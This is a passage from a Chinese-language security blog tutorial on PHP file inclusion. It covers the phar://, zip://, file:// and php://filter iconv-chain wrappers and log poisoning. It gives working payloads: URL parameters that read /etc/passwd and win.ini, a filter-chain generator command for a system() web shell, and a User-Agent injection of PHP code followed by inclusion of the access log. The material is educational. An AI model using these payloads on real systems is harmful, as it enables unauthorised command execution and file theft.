+<li><strong>包含 phar 内部的 PHP 文件</strong>；</li>
+<li><strong>利用 phar metadata 触发反序列化</strong>（PHP 7 为主）</li>
+</ol>
+<p><code>phar://</code> 协议的本职工作是访问PHP归档文件（Phar archive）。但它的一个特性被安全研究者利用：<code>phar</code> 文件的元数据（metadata）部分，是以<strong>序列化</strong>的形式存储用户自定义信息的。</p>
+<p><code>phar://</code> 的本来作用（即官方设计初衷）非常正当且实用：<strong>它是 PHP 归档文件（PHP Archive）的流包装器，用于将多个文件打包成一个单独的压缩包，并允许 PHP 直接读取或执行包内的文件</strong></p>
+<h3 id="无需解压，直接读取包内文件"><a href="#无需解压，直接读取包内文件" class="headerlink" title="无需解压，直接读取包内文件"></a>无需解压，直接读取包内文件</h3><p>这是 <code>phar://</code> 流包装器最常用的场景。你不需要把 <code>.phar</code> 文件解压到硬盘上，就可以直接用标准的 PHP 文件操作函数来访问包里面的内容。</p>
+<h3 id="存储元数据（Manifest）"><a href="#存储元数据（Manifest）" class="headerlink" title="存储元数据（Manifest）"></a>存储元数据（Manifest）</h3><p><code>Phar</code> 归档文件除了包含具体的文件和目录结构外，还允许开发者存储一段<strong>元数据（Metadata）</strong>。这段元数据通常被用来记录这个包的版本号、作者、依赖信息，或者是缓存配置等。</p>
+<ul>
+<li>在代码中，可以通过 <code>Phar::getMetadata()</code> 来读取这些信息。</li>
+</ul>
+<h2 id="zip"><a href="#zip" class="headerlink" title="zip://"></a><code>zip://</code></h2><h3 id="7-1-用法"><a href="#7-1-用法" class="headerlink" title="7.1 用法"></a>7.1 用法</h3><p>压缩包内有 <code>shell.php</code>：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=zip:///var/www/uploads/evil.zip%23shell.php</span><br></pre></td></tr></table></figure>
+
+<p><code>#</code> 是 URL 片段标识符，必须编码成 <code>%23</code>。</p>
+<p>条件：</p>
+<ul>
+<li>PHP 安装了 zip 扩展；</li>
+<li>不需要 <code>allow_url_include=On</code>；</li>
+<li>压缩包可以改名为 <code>.jpg</code>，通常仍能按内容识别。</li>
+</ul>
+<h3 id="7-2-后缀拼接"><a href="#7-2-后缀拼接" class="headerlink" title="7.2 后缀拼接"></a>7.2 后缀拼接</h3><p>代码自动补 <code>.php</code>：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=zip:///var/www/uploads/evil.zip%23shell</span><br></pre></td></tr></table></figure>
+
+<p>最终内部路径是 <code>shell.php</code>。</p>
+<h3 id="file"><a href="#file" class="headerlink" title="file://"></a><code>file://</code></h3><p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=file:///etc/passwd</span><br></pre></td></tr></table></figure>
+
+<p>Windows：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=file:///C:/Windows/win.ini</span><br></pre></td></tr></table></figure>
+
+<p>特点：</p>
+<ul>
+<li>本地文件包装器，通常不受 <code>allow_url_include</code> 限制；</li>
+<li>仍受 <code>open_basedir</code> 限制；</li>
+<li>如果代码补 <code>.php</code>，<code>file:///etc/passwd</code> 会变成 <code>/etc/passwd.php</code>，失败；老版本可用 <code>%00</code> 截断。</li>
+</ul>
+<p><strong>它是用来访问本地文件系统（Local File System）的标准流包装器。</strong></p>
+<p>在某些特定的框架或函数中，直接输入路径可能会被当成相对路径拼接。加上 <code>file://</code> 可以强制 PHP 去读取本地绝对路径的文件，不受当前工作目录的限制。</p>
+<h2 id="拓展："><a href="#拓展：" class="headerlink" title="拓展："></a>拓展：</h2><p><code>convert.iconv</code> 是 PHP 文件操作函数（如 <code>include</code>、<code>file_get_contents</code>）在读取数据流时，可以挂载的一个<strong>过滤器（Filter）</strong>。它的官方定义是：<strong>使用 <code>iconv</code> 函数处理所有流数据</strong>。</p>
+<p>这意味着，当 PHP 从文件或网络读取数据时，这个过滤器会<strong>实时地</strong>将数据从一种字符编码（input-encoding）转换为另一种（output-encoding），然后再交给后续的代码处理。它的基本语法结构就是 <code>convert.iconv.&lt;输入编码&gt;.&lt;输出编码&gt;</code>，或者使用斜杠分隔 <code>convert.iconv.&lt;输入编码&gt;/&lt;输出编码&gt;</code></p>
+<h3 id="iconv-过滤链：无文件-RCE"><a href="#iconv-过滤链：无文件-RCE" class="headerlink" title="iconv 过滤链：无文件 RCE"></a>iconv 过滤链：无文件 RCE</h3><p><code>convert.iconv</code> 可以做字符集转换。攻击者可以把多个转换组合起来，利用：</p>
+<ul>
+<li><code>convert.iconv.UTF8.CSISO2022KR</code> 会固定前缀 <code>\x1b$)C</code>；</li>
+<li><code>convert.base64-decode</code> 对非法字符比较宽容；</li>
+<li><code>convert.base64-encode</code> 再编码，相当于过滤掉无效字符；</li>
+<li>反复“构造一个 base64 字符 → 解码&#x2F;重编码”，最终生成任意 base64 字符串，再解码成 PHP 代码。</li>
+</ul>
+<p>工具：</p>
+<p>bash</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 php_filter_chain_generator.py --chain &#x27;&lt;?=system($_GET[0]);?&gt;&#x27;</span><br></pre></td></tr></table></figure>
+
+<p>输出通常形如：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">php://filter/convert.iconv...|convert.base64-decode.../resource=php://temp</span><br></pre></td></tr></table></figure>
+
+<p>直接作为 <code>file</code> 参数：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=php://filter/.../resource=php://temp</span><br></pre></td></tr></table></figure>
+
+<p>特点：</p>
+<ul>
+<li>不需要上传文件；</li>
+<li>不需要写文件；</li>
+<li><code>php://temp</code> 是空流，但过滤链可以“无中生有”生成内容；</li>
+<li><code>php://temp</code> 可以接受 <code>.php</code> 后缀，例如 <code>php://temp.php</code>，所以能绕过自动补后缀；</li>
+<li>需要 <code>iconv</code> 扩展；</li>
+<li>过滤链很长，受 URL 长度、PHP 版本、过滤器数量限制影响；</li>
+<li>不同系统的 iconv 编码别名不同，链可能需要调整。</li>
+</ul>
+<p><code>php://temp</code> 是 PHP 中的一个内建<strong>读写数据流</strong>，它的设计初衷是提供一个临时的、类似文件的工作区，但其行为很巧妙：<strong>数据会先保存在内存中，当大小超过一个阈值（默认 2MB）时，才会自动转存到系统的临时文件中</strong>。你可以通过 <code>/maxmemory:NN</code> 参数来精确控制这个内存阈值。</p>
+<h3 id="💡-核心特性：内存与磁盘的自动切换"><a href="#💡-核心特性：内存与磁盘的自动切换" class="headerlink" title="💡 核心特性：内存与磁盘的自动切换"></a>💡 核心特性：内存与磁盘的自动切换</h3><p>它与另一个类似的流 <code>php://memory</code> 的核心区别在于对内存的使用策略。</p>
+<ul>
+<li><strong><code>php://memory</code><strong>：</strong>始终</strong>将所有数据保存在内存中。如果数据量过大，可能会耗尽内存。</li>
+<li><strong><code>php://temp</code><strong>：</strong>智能切换</strong>。少量数据在内存中处理，速度快；数据量超过阈值后自动转存到磁盘，避免内存溢出。</li>
+</ul>
+<p>这种设计让它在处理不确定大小的数据时非常高效，兼具了内存的速度和磁盘的容量。</p>
+<h2 id="日志包含"><a href="#日志包含" class="headerlink" title="日志包含"></a>日志包含</h2><h3 id="日志包含-1"><a href="#日志包含-1" class="headerlink" title="日志包含"></a>日志包含</h3><p>把 PHP 代码写进 Web 日志：</p>
+<p>http</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">User-Agent: &lt;?php system($_GET[&#x27;c&#x27;]);?&gt;</span><br></pre></td></tr></table></figure>
+
+<p>然后包含：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?file=/var/log/apache2/access.log&amp;c=id</span><br></pre></td></tr></table></figure>
+
+<p>常见日志路径：</p>
+<p>代码块</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">/var/log/apache2/access.log</span><br><span class="line">/var/log/httpd/access_log</span><br><span class="line">/usr/local/apache/logs/access_log</span><br><span class="line">/var/log/nginx/access.log</span><br></pre></td></tr></table></figure>
+
+<p>条件：</p>
+<ul>
+<li>Web 用户可读日志；</li>
+<li>日志记录 User-Agent 原始内容；</li>
+<li>没有把 <code>&lt;?php</code> 过滤&#x2F;转义；</li>
+<li><code>include_once</code> 时注意同一路径只包含一次。</li>
+</ul>
+
+    </div>
+    <footer class="article-footer">
+        <a data-aos="zoom-in" href="/2026/11/25/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E/#comments" class="article-comment-link">
+          <span class="post-comments-count waline-comment-count" data-path="/2026/11/25/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E/" itemprop="commentCount"></span>
+          留言
+        </a>
+        <span data-aos="zoom-in" class="article-visitor-link">
+          <span class="waline-pageview-count" data-path="/2026/11/25/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E/">0</span>
+          <em class="post-meta-item-text">阅读量</em>
+        </span>
+        <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/" title="网络安全" data-aos="zoom-in">网络安全</a>
+
+        <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item" data-aos="zoom-in"><a class="article-tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" rel="tag" title="文件包含">文件包含</a></li></ul>
+
+    </footer>
+  </div>
+    <nav id="article-nav" aria-label="Article navigation" data-aos="fade-up">
+    <div class="article-nav-link-wrap right">
+          <img data-src="/images/banner.webp" data-sizes="auto" alt="信息泄露" class="lazyload">
+      <a href="/2026/11/25/%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2/" aria-label="后一篇: 信息泄露"  title="后一篇: 信息泄露"></a>
+      <div class="article-nav-caption">后一篇</div>
+      <h3 class="article-nav-title">
+          信息泄露
+      </h3>
+    </div>
+  </nav>
+
+</article>
+
+  <section id="comments" data-aos="fade-up">
+    <div class="comment-header">
+        
+      <h2 class="comment-title">说些什么吧！</h2>
+      <div class="comment-selector">
+        <div class="comment-selector-wrap">
+            <div class="selector-item" data-selector="waline">
+              <span>waline</span>
+            </div>
+        </div>
+      </div>
+    </div>
+    <div class="comment-content">
+          <div class="comment waline-comment" data-aos="fade-up"
+            id="waline-comment">
+          </div>
+    </div>
+  </section>
+
+</section>
+        </div>
+        <footer id="footer" aria-label="Site footer">
+  <div style="width: 100%; overflow: hidden">
+    <div class="footer-line"></div>
+  </div>
+  <div id="footer-info">
+    <div>
+      <span class="icon-copyright"></span>
+        2026
+        <span class="footer-info-sep rotate"></span>
+      tong-rainbow
+    </div>
+      <div>
+        <span class="icon-brush"></span>
+        13.4k
+        &nbsp;|&nbsp;
+        <span class="icon-coffee"></span>
+        00:59
+      </div>
+      <div>
+        <span class="icon-eye"></span>
+        <span id="busuanzi_container_site_pv">总访问量&nbsp;<span id="busuanzi_value_site_pv"></span></span>
+        &nbsp;|&nbsp;
+        <span class="icon-user"></span>
+        <span id="busuanzi_container_site_uv">总访客量&nbsp;<span id="busuanzi_value_site_uv"></span></span>
+      </div>
+  </div>
+</footer>
+
+          <div class="sidebar-top">
+            <div class="sidebar-top-taichi rotate"></div>
+            <div class="arrow-up"></div>
+          </div>
+        <div id="mask" class="hide"></div>
+      </div>
+      <nav id="mobile-nav" aria-label="Mobile navigation">
+  <div class="sidebar-wrap">
+        <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E"><span class="toc-number">1.</span> <span class="toc-text">文件包含漏洞</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%A6%82%E5%BF%B5"><span class="toc-number">1.1.</span> <span class="toc-text">文件包含概念</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E-1"><span class="toc-number">1.2.</span> <span class="toc-text">文件包含漏洞</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E6%A0%B8%E5%BF%83%E5%87%BD%E6%95%B0%EF%BC%88PHP%EF%BC%89"><span class="toc-number">1.3.</span> <span class="toc-text">文件包含漏洞核心函数（PHP）</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%88%86%E7%B1%BB%EF%BC%88%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%B8%B8%E4%B8%8E%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E7%9B%B8%E7%BB%93%E5%90%88%EF%BC%89"><span class="toc-number">1.4.</span> <span class="toc-text">文件包含漏洞分类（文件包含漏洞常与文件上传漏洞相结合）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%9C%AC%E5%9C%B0%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%EF%BC%88FLI%EF%BC%89"><span class="toc-number">1.4.1.</span> <span class="toc-text">本地文件包含漏洞（FLI）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%BF%9C%E7%A8%8B%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%EF%BC%88RFI%EF%BC%89"><span class="toc-number">1.4.2.</span> <span class="toc-text">远程文件包含漏洞（RFI）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#PHP%E4%BC%AA%E5%8D%8F%E8%AE%AE"><span class="toc-number">1.5.</span> <span class="toc-text">PHP伪协议</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#PHP-%E4%BC%AA%E5%8D%8F%E8%AE%AE%E6%80%BB%E8%A7%88"><span class="toc-number">1.5.0.1.</span> <span class="toc-text">PHP 伪协议总览</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#php-filter%EF%BC%9A%E6%9C%80%E9%87%8D%E8%A6%81%E7%9A%84%E5%8D%8F%E8%AE%AE"><span class="toc-number">1.6.</span> <span class="toc-text">php:&#x2F;&#x2F;filter：最重要的协议</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#3-1-%E8%AF%AD%E6%B3%95"><span class="toc-number">1.6.1.</span> <span class="toc-text">3.1 语法</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#php-input"><span class="toc-number">1.7.</span> <span class="toc-text">php:&#x2F;&#x2F;input</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#4-1-%E7%9B%B4%E6%8E%A5-RCE"><span class="toc-number">1.7.1.</span> <span class="toc-text">4.1 直接 RCE</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#data"><span class="toc-number">1.8.</span> <span class="toc-text">data:&#x2F;&#x2F;</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#5-1-%E5%9F%BA%E6%9C%AC%E7%94%A8%E6%B3%95"><span class="toc-number">1.8.1.</span> <span class="toc-text">5.1 基本用法</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%90%8E%E7%BC%80%E6%8B%BC%E6%8E%A5"><span class="toc-number">1.8.2.</span> <span class="toc-text">后缀拼接</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#phar"><span class="toc-number">1.9.</span> <span class="toc-text">phar:&#x2F;&#x2F;</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%97%A0%E9%9C%80%E8%A7%A3%E5%8E%8B%EF%BC%8C%E7%9B%B4%E6%8E%A5%E8%AF%BB%E5%8F%96%E5%8C%85%E5%86%85%E6%96%87%E4%BB%B6"><span class="toc-number">1.9.1.</span> <span class="toc-text">无需解压，直接读取包内文件</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AD%98%E5%82%A8%E5%85%83%E6%95%B0%E6%8D%AE%EF%BC%88Manifest%EF%BC%89"><span class="toc-number">1.9.2.</span> <span class="toc-text">存储元数据（Manifest）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#zip"><span class="toc-number">1.10.</span> <span class="toc-text">zip:&#x2F;&#x2F;</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#7-1-%E7%94%A8%E6%B3%95"><span class="toc-number">1.10.1.</span> <span class="toc-text">7.1 用法</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-2-%E5%90%8E%E7%BC%80%E6%8B%BC%E6%8E%A5"><span class="toc-number">1.10.2.</span> <span class="toc-text">7.2 后缀拼接</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#file"><span class="toc-number">1.10.3.</span> <span class="toc-text">file:&#x2F;&#x2F;</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8B%93%E5%B1%95%EF%BC%9A"><span class="toc-number">1.11.</span> <span class="toc-text">拓展：</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#iconv-%E8%BF%87%E6%BB%A4%E9%93%BE%EF%BC%9A%E6%97%A0%E6%96%87%E4%BB%B6-RCE"><span class="toc-number">1.11.1.</span> <span class="toc-text">iconv 过滤链：无文件 RCE</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%F0%9F%92%A1-%E6%A0%B8%E5%BF%83%E7%89%B9%E6%80%A7%EF%BC%9A%E5%86%85%E5%AD%98%E4%B8%8E%E7%A3%81%E7%9B%98%E7%9A%84%E8%87%AA%E5%8A%A8%E5%88%87%E6%8D%A2"><span class="toc-number">1.11.2.</span> <span class="toc-text">💡 核心特性：内存与磁盘的自动切换</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E5%8C%85%E5%90%AB"><span class="toc-number">1.12.</span> <span class="toc-text">日志包含</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%97%A5%E5%BF%97%E5%8C%85%E5%90%AB-1"><span class="toc-number">1.12.1.</span> <span class="toc-text">日志包含</span></a></li></ol></li></ol></li></ol>
+</div>
+</div>
+        <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/avatar/avatar.png" data-sizes="auto" alt="tong-rainbow" class="lazyload">
+  <div class="sidebar-author-name">tong-rainbow</div>
+  <div class="sidebar-description"></div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">10</div>
+  </div>
+  <div class="sidebar-state-category">
+    <div>分类</div>
+    <div class="sidebar-state-number">1</div>
+  </div>
+  <div class="sidebar-state-tag">
+    <div>标签</div>
+    <div class="sidebar-state-number">5</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/message" aria-label="留言板"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">留言板</div>
+      </div>
+</div>
+</div>
+  </div>
+      <div class="sidebar-btn-wrapper">
+        <div class="sidebar-toc-btn current"></div>
+        <div class="sidebar-common-btn"></div>
+      </div>
+</nav>
+
+    </div>
+    
+<script src="https://npm.webcache.cn/lazysizes@5.3.2/lazysizes.min.js" integrity="sha384-3gT&#x2F;vsepWkfz&#x2F;ff7PpWNUeMzeWoH3cDhm&#x2F;A8jM7ouoAK0&#x2F;fP&#x2F;9bcHHR5kHq2nf+e" crossorigin="anonymous"></script>
+
+
+<script src="https://npm.webcache.cn/clipboard@2.0.11/dist/clipboard.min.js" integrity="sha384-J08i8An&#x2F;QeARD9ExYpvphB8BsyOj3Gh2TSh1aLINKO3L0cMSH2dN3E22zFoXEi0Q" crossorigin="anonymous"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+  
+<script src="/js/aos.js"></script>
+
+  <script>
+    var aosInit = () => {
+      AOS.init({
+        duration: 1000,
+        easing: "ease",
+        once: true,
+        offset: 50,
+      });
+    };
+    if (document.readyState === 'loading') {
+      document.addEventListener('DOMContentLoaded', aosInit);
+    } else {
+      aosInit();
+    }
+  </script>
+
+
+<script src="/js/pjax_script.js" data-pjax></script>
+
+
+
+
+  <script>
+    var setupFirework = () => {
+      if (!false || !window.matchMedia('(max-width: 768px)').matches) {
+        window.firework && window.firework(JSON.parse('{"excludeElements":["a","button"],"particles":[{"shape":"circle","move":["emit"],"easing":"easeOutExpo","colors":["var(--red-1)","var(--red-2)","var(--red-3)","var(--red-4)"],"number":20,"duration":[1200,1800],"shapeOptions":{"radius":[16,32],"alpha":[0.3,0.5]}},{"shape":"circle","move":["diffuse"],"easing":"easeOutExpo","colors":["var(--red-0)"],"number":1,"duration":[1200,1800],"shapeOptions":{"radius":20,"alpha":[0.2,0.5],"lineWidth":6}}]}'));
+      }
+    }
+  </script>
+  
+<script src="https://npm.webcache.cn/mouse-firework@0.2.0/dist/index.umd.js" integrity="sha384-qi9WggRt19tv8Vc7pCHW3ulMNLwrn515zaLEWZjl1px07vz8+pUoWX8n1rgq282T" crossorigin="anonymous" onload="setupFirework()" defer></script>
+
+
+
+
+
+
+<div id="lazy-script">
+  <div>
+      
+      
+      <script data-pjax>
+        window.REIMU_POST = {
+          author: "tong-rainbow",
+          title: "文件包含漏洞",
+          url: "https://tong-rainbow.github.io/2026/11/25/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E/",
+          excerpt: "",
+          description: "",
+          stripContent: "文件包含漏洞文件包含概念在软件开发中，文件包含是一种代码复用技术，指程序在运行，通过特定语法将另一个文件的内容嵌入到当前文件中，从而直接使用该文件的代码、数据或资源、减少开发的代码。 文件包含漏洞文件包含漏洞（File Inclusion Vulnerability）是指应用程序中存在的一种安全漏洞，攻击者通过利用该漏洞可以在应用程序中执行任意代码。文件包含漏洞通常出现在动态网页中，攻击者通过在URL中注入恶意代码，使应用程序将恶意代码作为正常代码执行。这种漏洞的危害性很大，攻击者可以利用该漏洞",
+          date: "Wed Nov 25 2026 18:08:49 GMT+0800",
+          updated: "Thu Nov 26 2026 20:13:25 GMT+0800",
+          cover: "/images/banner.webp",
+        };
+      </script>
+        
+<script src="/js/insert_highlight.js" data-pjax></script>
+
+      
+<script src="/js/tabs.js" data-pjax defer></script>
+
+      <script type="module" data-pjax>
+        (async () => {
+          const PhotoSwipeLightbox = (await safeImport("https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe-lightbox.esm.min.js", "sha384-DiL6M/gG+wmTxmCRZyD1zee6lIhawn5TGvED0FOh7fXcN9B0aZ9dexSF/N6lrZi/")).default;
+          const initPswp = (gallery, children) => {
+            if (_$$(`${gallery} ${children}`).length > 0) {
+              new PhotoSwipeLightbox({
+                gallery,
+                children,
+                pswpModule: () => safeImport("https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.esm.min.js", "sha384-WkkO3GCmgkC3VQWpaV8DqhKJqpzpF9JoByxDmnV8+oTJ7m3DfYEWX1fu1scuS4+s")
+              }).init();
+            }
+          }
+          const pswp = () => {
+            initPswp('.article-entry', 'a.article-gallery-item');
+            initPswp('.article-gallery', 'a.article-gallery-item');
+          }
+          pswp();
+        })();
+      </script>
+        
+
+<script data-pjax>
+  var loadScript = (src, integrity) => {
+    const script = document.createElement('script');
+    script.src = src;
+    if (integrity) script.integrity = integrity;
+    script.crossOrigin = 'anonymous';
+    return script;
+  };
+
+  var commentConfigKeys = ["waline"];
+  var commentConfig = {
+    waline: {
+      enable: true,
+      load: async () => {
+        const container = document.querySelector('.waline-comment');
+        if (!container) return;
+        container.style.display = 'block';
+
+        let walineInit;
+        const walineCdn = 'https://npm.webcache.cn/@waline/client@2.15.8/dist/waline.mjs';
+        const walineIntegrity = 'sha384-9sbqJjrfGjbkI6/PI4nU/MvBfEmkkPC4YK9I4zBeMIf1CVCZdCMH/KinBEAZII/5';
+
+        const module = await safeImport(walineCdn, walineIntegrity);
+        walineInit = module.init;
+
+        window.walineInstance = walineInit({
+          el: '.waline-comment',
+          serverURL: 'https://49.233.130.182',
+          lang: document.documentElement.lang || 'en',
+          locale: {},
+          emoji: ["https://unpkg.com/@waline/emojis@1.2.0/weibo","https://unpkg.com/@waline/emojis@1.2.0/alus","https://unpkg.com/@waline/emojis@1.2.0/bilibili","https://unpkg.com/@waline/emojis@1.2.0/qq","https://unpkg.com/@waline/emojis@1.2.0/tieba","https://unpkg.com/@waline/emojis@1.2.0/tw-emoji"],
+          meta: ["nick","mail","link"],
+          requiredMeta: ["nick","mail"],
+          wordLimit: JSON.parse('0'),
+          comment: true,
+          pageSize: JSON.parse('10'),
+          dark: 'html[data-theme="dark"]',
+          pageview: JSON.parse('true'),
+        });
+      }
+    },
+  }
+  commentConfig.enable = commentConfigKeys.some(key => commentConfig[key].enable);
+
+  var defaultComment = '';
+  if (commentConfig.enable) {
+    // 1. 首先检查localStorage中是否有保存的评论类型
+    var savedCommentType = localStorage.getItem('commentType');
+    
+    // 2. 如果localStorage中有值且对应的评论系统可用，就使用它
+    if (savedCommentType) {
+      if (commentConfig[savedCommentType]?.enable) {
+        defaultComment = savedCommentType;
+      }
+    }
+    
+    // 3. 如果localStorage无效，检查配置的默认评论系统
+    if (!defaultComment) {
+      var configDefault = 'waline';
+      if (commentConfig[configDefault]?.enable) {
+        defaultComment = configDefault;
+      }
+    }
+    
+    // 4. 如果前两项都无效，按指定顺序找到第一个可用的评论系统
+    if (!defaultComment) {
+      defaultComment = commentConfigKeys.find(sys => commentConfig[sys].enable) || '';
+    }
+  }
+  function loadComments() {
+    if (!commentConfig.enable) return;
+    const loadedComments = {
+      valine: false,
+      waline: false,
+      twikoo: false,
+      gitalk: false,
+      giscus: false,
+      utterances: false,
+      beaudar: false,
+      disqus: false,
+    };
+
+    // 隐藏所有评论容器
+    const hideAllComments = () => {
+      const commentContainers = document.querySelectorAll('.comment');
+      commentContainers.forEach(container => {
+        container.style.display = 'none';
+      });
+    };
+
+    // 按需加载评论系统
+    const loadCommentSystem = (type) => {
+      if (loadedComments[type]) {
+        // 如果已加载，只需显示对应容器
+        document.querySelector(`.${type}-comment`).style.display = 'block';
+        return;
+      }
+
+      // 根据类型加载对应的脚本
+      commentConfig[type]?.load();
+      loadedComments[type] = true;
+    };
+
+    // 评论组件选择器
+    const changeActiveCommentItems = (item) => {
+      const commentItems = document.querySelectorAll('.selector-item');
+      for (let i = 0; i < commentItems.length; i++) {
+        commentItems[i].classList.remove('active');
+      }
+      item.classList.add('active');
+
+      // 获取要加载的评论系统类型
+      const commentType = item.getAttribute('data-selector');
+
+      // 隐藏所有评论系统
+      hideAllComments();
+
+      // 加载选中的评论系统
+      loadCommentSystem(commentType);
+    };
+
+    const commentInit = () => {
+      // 评论组件选择器点击事件
+      const commentItems = document.querySelectorAll('.selector-item');
+      for (let item of commentItems) {
+        item.addEventListener('click', () => {
+          // 保存选择器状态
+          const commentType = item.getAttribute('data-selector');
+          window.localStorage.setItem('commentType', commentType);
+          // 切换选中状态
+          changeActiveCommentItems(item);
+        });
+      }
+
+      // 检查是否需要加载默认评论系统
+      if (defaultComment) {
+        const defaultSelectorItem = document.querySelector(`[data-selector="${defaultComment}"]`);
+        if (!defaultSelectorItem) return;
+        defaultSelectorItem.style.display = 'block';
+        defaultSelectorItem.classList.add('active');
+        loadCommentSystem(defaultComment);
+      }
+    }
+
